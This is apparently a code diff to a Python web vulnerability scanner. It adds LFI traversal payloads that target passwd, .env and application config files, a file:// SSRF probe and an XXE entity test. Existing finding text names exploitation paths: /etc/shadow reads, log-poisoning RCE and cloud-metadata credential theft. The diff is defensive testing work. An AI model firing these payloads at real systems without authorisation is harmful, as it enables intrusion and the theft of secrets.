@@ -100,7 +100,11 @@ _SQLI_ERROR_PATTERNS = re.compile(
     re.IGNORECASE,
 )
 
-# LFI: path traversal payloads (shallow through 6 levels deep)
+# LFI: path traversal payloads (shallow through 6 levels deep).
+# Classpath/resource-relative readers (Java getResourceAsStream and
+# kin) cannot reach /etc/passwd but happily walk to sibling config:
+# application.properties / WEB-INF/web.xml signatures prove the same
+# traversal with a negative control in the validator.
 _LFI_PAYLOADS = [
     ("../../etc/passwd", "root:x:0:0:"),
     ("../../../../../etc/passwd", "root:x:0:0:"),
@@ -109,10 +113,21 @@ _LFI_PAYLOADS = [
     ("..\\..\\windows\\win.ini", "[extensions]"),
     ("....//....//....//....//etc/passwd", "root:x:0:0:"),
     ("/etc/passwd", "root:x:0:0:"),
+    ("../application.properties", "server.port="),
+    ("../../application.properties", "server.port="),
+    ("../../../application.properties", "server.port="),
+    ("../../../../application.properties", "server.port="),
+    ("../../WEB-INF/web.xml", "<web-app"),
+    ("../../../WEB-INF/web.xml", "<web-app"),
+    ("../.env", "SECRET_KEY"),
+    ("../../.env", "SECRET_KEY"),
 ]
 
-# SSRF: internal address probes
+# SSRF: internal address probes. file:// reaches local files on
+# URL-fetchers that accept non-http schemes; the passwd signature
+# is checked against baseline + invalid-URL controls.
 _SSRF_PAYLOADS = [
+    "file:///etc/passwd",
     "http://127.0.0.1:80",
     "http://localhost:80",
     "http://[::1]:80",
@@ -182,6 +197,23 @@ class VulnScanner(BaseScanner):
     def description(self) -> str:
         return "Active vulnerability testing (XSS, SQLi, SSRF, LFI, Open Redirect, SSTI, CRLF, Command Injection)"
 
+    def _target_cap(self, targets: List[Dict]) -> int:
+        """Testing cap: observed inputs on a loopback lab get room.
+
+        A template-driven app exposes ~150 endpoints whose params
+        are all observed (JS templates/forms); the old 100 cap
+        starved two thirds of them regardless of score. Remote
+        targets keep the conservative cap (request economy).
+        """
+        n_catalog = sum(1 for t in targets if t.get("catalog"))
+        host = (urlparse(getattr(self._settings, "url", "") or "")
+                .hostname or "").lower()
+        if host in ("127.0.0.1", "localhost", "::1") \
+                or host.startswith("127."):
+            n_observed = sum(1 for t in targets if not t.get("inferred"))
+            return max(160, min(400, n_observed + 20, n_catalog + 400))
+        return max(100, min(160, n_catalog + 20))
+
     def scan(self) -> ScanResult:
         start = time.time()
         self._requests_sent = 0
@@ -199,8 +231,7 @@ class VulnScanner(BaseScanner):
                 f"{t.get('method')}:{t.get('content_type')}:"
                 f"{t.get('base_url')}|{t.get('param')}|"
                 f"{sorted((t.get('all_params') or {}).items())}"),
-            cap=max(100, min(160, sum(
-                1 for t in targets if t.get("catalog")) + 20)))
+            cap=self._target_cap(targets))
         if not targets:
             self._log("No parameterized URLs found to test")
             return self._build_result(start, tested=0, authorized=authorized, requests_sent=0)
@@ -292,7 +323,8 @@ class VulnScanner(BaseScanner):
                         source: str, method: str = "GET", content_type: str = "query",
                         inferred: bool = False, csrf_header: str = "",
                         page_url: str = "", catalog: bool = False,
-                        path_template: bool = False) -> None:
+                        path_template: bool = False,
+                        xml_elements=None) -> None:
             if not _is_valid_http_url(base_url) or not param:
                 return
             # Never fuzz session-ending / destructive actions:
@@ -335,6 +367,7 @@ class VulnScanner(BaseScanner):
                         "page_url": page_url,
                         "catalog": catalog,
                         "path_template": path_template,
+                        "xml_elements": list(xml_elements or []),
                     })
                 return
             seen.add(key)
@@ -351,6 +384,7 @@ class VulnScanner(BaseScanner):
                 "page_url": page_url,
                 "catalog": catalog,
                 "path_template": path_template,
+                "xml_elements": list(xml_elements or []),
             }
             by_key[key] = entry
             if inferred:
@@ -549,7 +583,7 @@ class VulnScanner(BaseScanner):
                     # JSON.stringify) decides replay format: a JSON login
                     # probed as form data never reaches the handler.
                     meta_ctype = str(meta.get("content_type", "") or "").lower()
-                    if req_method == "POST" and meta_ctype in ("json", "form"):
+                    if req_method == "POST" and meta_ctype in ("json", "form", "xml"):
                         req_ctype = meta_ctype
                     else:
                         req_ctype = "form" if req_method == "POST" else "query"
@@ -682,6 +716,8 @@ class VulnScanner(BaseScanner):
                                     meta.get("csrf_header", "") or ""),
                                 page_url=str(meta.get("page_url", "") or ""),
                                 catalog=bool(meta.get("catalog_form")),
+                                xml_elements=meta.get("xml_elements")
+                                or None,
                             )
                     elif inferred_set:
                         all_p = {p: "test" for p in sorted(inferred_set)}
@@ -769,9 +805,8 @@ class VulnScanner(BaseScanner):
         # Catalog assignment targets get cheap primed differentials
         # (budget-capped in the phase), so a wider cap there does
         # not re-create the generic-matrix request blowup.
-        n_catalog = sum(1 for t in combined if t.get("catalog"))
         cap = 1000 if getattr(self, "_perf_cache", None) else \
-            max(100, min(160, n_catalog + 20))
+            self._target_cap(combined)
         return combined[:cap]
 
     async def _run_tests(self, targets: List[Dict]) -> None:
@@ -809,6 +844,9 @@ class VulnScanner(BaseScanner):
                     self._log(f"  Testing {i+1}/{len(targets)}: {target['param']}@{target['base_url'][:50]}")
                 baseline_cache: Dict[str, Tuple[int, Dict[str, str], str, str]] = {}
                 async with sem:
+                    if target.get("content_type") == "xml":
+                        await self._test_xxe(session, None, target, proxy)
+                        return
                     if not gated_only:
                         await self._test_xss(session, None, target, proxy)
                         await self._test_sqli(session, None, target, proxy, baseline_cache=baseline_cache)
@@ -1485,7 +1523,12 @@ class VulnScanner(BaseScanner):
         """
         method = str(target.get("method", "GET") or "GET").upper()
         is_stored_candidate = method in ("POST", "PUT", "PATCH")
-        stored_canary = f"wrsxss{secrets.token_hex(6)}" if is_stored_candidate else ""
+        # Persistent XSS also rides GET parameters (?comment=<svg…>
+        # stored server-side, rendered on the bare page). Record a
+        # unique-canary stored probe for every target; the rescan
+        # revisits the bare submit URL and only verbatim persistence
+        # counts, so reflected-only endpoints stay clean.
+        stored_canary = f"wrsxss{secrets.token_hex(6)}"
         stored_recorded = False
 
         async def _body() -> None:
@@ -1495,14 +1538,14 @@ class VulnScanner(BaseScanner):
             for idx, payload in enumerate(_XSS_PAYLOADS):
                 probe_canary = _XSS_CANARY
                 probe_payload = payload
-                if is_stored_candidate and idx == 0:
+                if idx == 0:
                     probe_canary = stored_canary
                     probe_payload = payload.replace(_XSS_CANARY, stored_canary)
                 try:
                     status, resp_headers, body, url = await self._dispatch_target_probe(
                         session, target, probe_payload, proxy, allow_redirects=True,
                     )
-                    if is_stored_candidate and idx == 0 and not stored_recorded:
+                    if idx == 0 and not stored_recorded:
                         stored_recorded = True
                         loc = resp_headers.get("location", "")
                         redirect_url = urljoin(target["base_url"], loc) if loc else ""
@@ -1536,11 +1579,17 @@ class VulnScanner(BaseScanner):
                     if ct and not any(t in ct for t in ("html", "xhtml", "xml", "svg")):
                         # JSON/plain API: reflection is not executable
                         # here; remaining XSS payloads would only burn
-                        # capped requests. Stored candidates keep going
-                        # (the canary may render elsewhere later).
-                        if not is_stored_candidate:
-                            return
-                        continue
+                        # capped requests. HTML fragments mislabeled
+                        # text/plain are the exception: the client
+                        # inserts them via innerHTML, so unencoded
+                        # markup executes in the app DOM. Stored
+                        # candidates keep going either way (the canary
+                        # may render elsewhere later).
+                        from ..validation.xss import is_html_fragment
+                        if not is_html_fragment(body):
+                            if not is_stored_candidate:
+                                return
+                            continue
 
                     # Check if our canary appears in response body
                     if probe_canary in body:
@@ -1679,10 +1728,29 @@ class VulnScanner(BaseScanner):
                     self._settings, "authorized", False):
                 return
             orig_val = target.get("original", "") or "1"
+            # Placeholder originals ("test") poison numeric contexts:
+            # id=test itself raises a SQL conversion error, making
+            # every error oracle look ambient. Use a typed benign
+            # baseline for id-like parameters.
+            typed_numeric = bool(re.search(
+                r"(?:^|_)(?:id|uid|pid|num|number|count|qty|amount|"
+                r"price|age|year|page|limit|offset)$",
+                target["param"], re.IGNORECASE)) or \
+                target["param"].lower().endswith("id")
+            if orig_val in ("test", "wrcontrol123") and typed_numeric:
+                orig_val = "1"
             try:
-                baseline_status, _, baseline_body, _ = await self._get_baseline(
-                    session, target, proxy, baseline_cache=baseline_cache,
-                )
+                if orig_val != (target.get("original", "") or "1"):
+                    baseline_status, _, baseline_body, _ = \
+                        await self._dispatch_target_probe(
+                            session, target, orig_val, proxy,
+                            allow_redirects=True)
+                else:
+                    baseline_status, _, baseline_body, _ = \
+                        await self._get_baseline(
+                            session, target, proxy,
+                            baseline_cache=baseline_cache,
+                        )
                 baseline_len = len(baseline_body)
             except Exception:
                 return
@@ -1703,7 +1771,12 @@ class VulnScanner(BaseScanner):
                 nonlocal control_has_error
                 if control_has_error is None:
                     control_has_error = False
-                    controls = ["wrcontrol123"]
+                    # Typed benign control: a text control in a
+                    # numeric context errors by conversion, which
+                    # would suppress every real error oracle.
+                    controls = ["2"] if re.fullmatch(
+                        r"[+-]?\d+(?:\.\d+)?", orig_val) \
+                        else ["wrcontrol123"]
                     if not re.fullmatch(r"[+-]?\d+(?:\.\d+)?", orig_val):
                         controls.append(f"{orig_val}''")
                     for control_val in controls:
@@ -1978,6 +2051,17 @@ class VulnScanner(BaseScanner):
                             false_status != baseline_status
                             or abs(false_len - baseline_len) > max(20, int(baseline_len * 0.2))
                             or false_sim < 0.75
+                            # Short structured bodies ({"present":true}
+                            # vs {"present":false}) diverge by one
+                            # token: similarity/length gates miss it,
+                            # but TRUE matching baseline while FALSE
+                            # differs from both is the same oracle. A
+                            # parameterized endpoint returns the
+                            # not-found body for TRUE too, so
+                            # true_matches already excludes it.
+                            or (false_body != true_body
+                                and false_body != baseline_body
+                                and true_body == baseline_body)
                         )
                     )
 
@@ -2024,6 +2108,70 @@ class VulnScanner(BaseScanner):
                 await _body()
         else:
             await _body()
+
+    # ------------------------------------------------------------------
+    # XXE Testing (XML body targets mined from JS DOM builders)
+    # ------------------------------------------------------------------
+
+    async def _test_xxe(self, session, sem, target, proxy) -> None:
+        """Candidate XXE via internal-entity expansion differential.
+
+        Internal expansion alone is not proof (hardened parsers may
+        expand internal entities while blocking external ones); the
+        XXE validator verifies only on external-entity evidence.
+        """
+        from ..validation.file_ssrf import build_xml_body
+
+        elements = list(target.get("xml_elements") or [])
+        root = (elements or ["root"])[0]
+        canary = f"wrxxe{secrets.token_hex(5)}"
+
+        async def _post(body: str):
+            self._requests_sent = getattr(self, "_requests_sent", 0) + 1
+            async with session.post(
+                    target["base_url"], data=body.encode(),
+                    headers={"Content-Type": "application/xml"},
+                    proxy=proxy, allow_redirects=True) as resp:
+                return resp.status, await resp.text(errors="ignore")
+
+        try:
+            _bs, benign_body = await _post(
+                build_xml_body(elements, "wrbenign123"))
+            if canary in benign_body:
+                return
+            status, body = await _post(build_xml_body(
+                elements, "&wrxxe;",
+                doctype=f'<!DOCTYPE {root} '
+                        f'[<!ENTITY wrxxe "{canary}">]>'))
+        except (aiohttp.ClientError, asyncio.TimeoutError):
+            return
+        if canary in body:
+            self._add_finding(Finding(
+                severity=Severity.HIGH,
+                category="vulns",
+                title=f"XXE: xml @ {urlparse(target['base_url']).path}",
+                description=(
+                    "XML parser expands internal DTD entities "
+                    f"(canary {canary} reflected); external-entity "
+                    "proof is decided by the XXE validator."),
+                evidence=f"Internal entity canary reflected: {canary}",
+                url=target["base_url"][:2000],
+                confidence="LIKELY",
+                remediation=(
+                    "Disable DTD processing / external entities in "
+                    "the XML parser (disallow DOCTYPE or set "
+                    "XMLConstants.ACCESS_EXTERNAL_DTD to empty)."),
+                metadata={
+                    "vuln_type": "XXE (XML External Entity)",
+                    "parameter": "__xml__",
+                    "payload": f'<!ENTITY wrxxe "{canary}">',
+                    "method": "POST",
+                    "content_type": "xml",
+                    "xml_elements": elements,
+                    "cwe": "CWE-611",
+                    "owasp": "A05:2021 Security Misconfiguration",
+                },
+            ))
 
     # ------------------------------------------------------------------
     # LFI Testing
@@ -2074,6 +2222,11 @@ class VulnScanner(BaseScanner):
                                 "parameter": target["param"],
                                 "payload": payload,
                                 "method": target.get("method", "GET"),
+                                "content_type": target.get(
+                                    "content_type", "query"),
+                                "original": target.get("original", ""),
+                                "all_params": dict(
+                                    target.get("all_params") or {}),
                                 "file_read": signature,
                                 "exploit": f"Read any file: ?{target['param']}=../../etc/shadow for password hashes. "
                                            f"Log poisoning -> RCE: inject PHP into access.log then include it. "
@@ -2124,7 +2277,15 @@ class VulnScanner(BaseScanner):
                     )
                     body_lower = body.lower()
 
-                    if "169.254.169.254" in ssrf_url or "metadata.google.internal" in ssrf_url:
+                    if ssrf_url.startswith("file://"):
+                        if "root:x:0:0:" in body and \
+                                "root:x:0:0:" not in orig_body_lower:
+                            confidence = "LIKELY"
+                            desc = ("Server fetched local file via "
+                                    f"{ssrf_url} (passwd signature)")
+                        else:
+                            continue
+                    elif "169.254.169.254" in ssrf_url or "metadata.google.internal" in ssrf_url:
                         ssrf_l = ssrf_url.lower()
                         imds_body = body_lower.replace(ssrf_l, "").replace(
                             urllib.parse.quote(ssrf_l, safe=""), ""
@@ -2174,6 +2335,11 @@ class VulnScanner(BaseScanner):
                             "parameter": target["param"],
                             "payload": ssrf_url,
                             "method": target.get("method", "GET"),
+                            "content_type": target.get(
+                                "content_type", "query"),
+                            "original": target.get("original", ""),
+                            "all_params": dict(
+                                target.get("all_params") or {}),
                             "exploit": f"Access internal services: ?{target['param']}=http://169.254.169.254/latest/meta-data/iam/security-credentials/ "
                                        f"for AWS keys. Scan internal network: ?{target['param']}=http://192.168.1.X:PORT/",
                             "impact": "Internal network access, cloud credential theft, port scanning",
